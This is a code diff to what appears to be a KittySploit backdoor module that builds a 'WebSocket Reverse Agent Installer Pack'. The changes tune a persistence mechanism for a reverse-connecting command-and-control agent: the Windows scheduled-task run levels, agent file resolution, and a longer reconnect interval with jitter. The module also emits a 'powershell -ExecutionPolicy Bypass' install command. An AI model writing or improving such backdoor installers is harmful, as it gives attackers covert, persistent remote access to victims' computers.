@@ -1,6 +1,7 @@
 from kittysploit import *
 
 from lib.c2.agent_installer import (
+    _ps1_agent_source_resolution_block,
     build_install_readme,
     build_linux_install_sh,
     build_windows_schtasks_install_ps1,
@@ -21,7 +22,7 @@ def _build_windows_ps1_schtasks_for_script(
 ) -> str:
     """Scheduled task that runs a .ps1 agent via powershell.exe -File."""
     install_dir = install_dir.rstrip("\\/")
-    run_level_xml = "HighestAvailable" if run_level.upper() == "HIGHEST" else "LeastPrivilege"
+    run_level_xml = "Highest" if run_level.upper() == "HIGHEST" else "Limited"
     trigger_map = {"ONLOGON": "AtLogon", "ONSTART": "AtStartup", "ONIDLE": "AtIdle"}
     trigger_flag = trigger_map.get(trigger.upper(), "AtLogon")
     return f"""# Requires Administrator
@@ -35,10 +36,9 @@ if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdenti
 }}
 
 New-Item -ItemType Directory -Force -Path $InstallDir | Out-Null
-$src = Join-Path (Get-Location) $Agent
-if (-not (Test-Path $src)) {{ $src = $Agent }}
-if (-not (Test-Path $src)) {{ throw "Missing agent file: $Agent" }}
-Copy-Item -Force $src (Join-Path $InstallDir $Agent)
+{_ps1_agent_source_resolution_block()}
+if (-not (Test-Path -LiteralPath $src)) {{ throw "Missing agent file: $Agent (looked beside install script, then current directory)" }}
+Copy-Item -Force -LiteralPath $src (Join-Path $InstallDir $Agent)
 
 $agentPath = Join-Path $InstallDir $Agent
 $psExe = Join-Path $env:WINDIR 'System32\\WindowsPowerShell\\v1.0\\powershell.exe'
@@ -75,7 +75,7 @@ class Module(Backdoor):
     use_ssl = OptBool(False, "Use wss:// on agent", False)
     agent_runtime = OptEnum(["python", "powershell"], "Agent language on disk", False)
     shell_binary = OptString("", "Shell override for Python agent (empty = auto)", False, True)
-    reconnect_base = OptInteger(15, "Seconds between reconnect attempts (base)", False)
+    reconnect_base = OptInteger(120, "Seconds between reconnect attempts (base)", False)
     jitter_percent = OptInteger(25, "Reconnect jitter percent", False)
 
     install_target = OptEnum(["both", "linux", "windows"], "Install scripts to generate", False)
@@ -196,7 +196,13 @@ class Module(Backdoor):
             if not self.write_out_dir(subdir + "install_windows.ps1", win_ps1):
                 print_error("Failed to write install_windows.ps1")
                 return False
-            windows_cmd = "powershell -ExecutionPolicy Bypass -File .\\install_windows.ps1"
+            windows_cmd = (
+                "powershell -ExecutionPolicy Bypass -File "
+                ".\\install_windows.ps1\n"
+                "# Or from anywhere:\n"
+                "# powershell -ExecutionPolicy Bypass -File "
+                r"C:\path\to\pack\install_windows.ps1"
+            )
 
         readme = build_install_readme(
             title="WebSocket Reverse Agent Installer Pack",
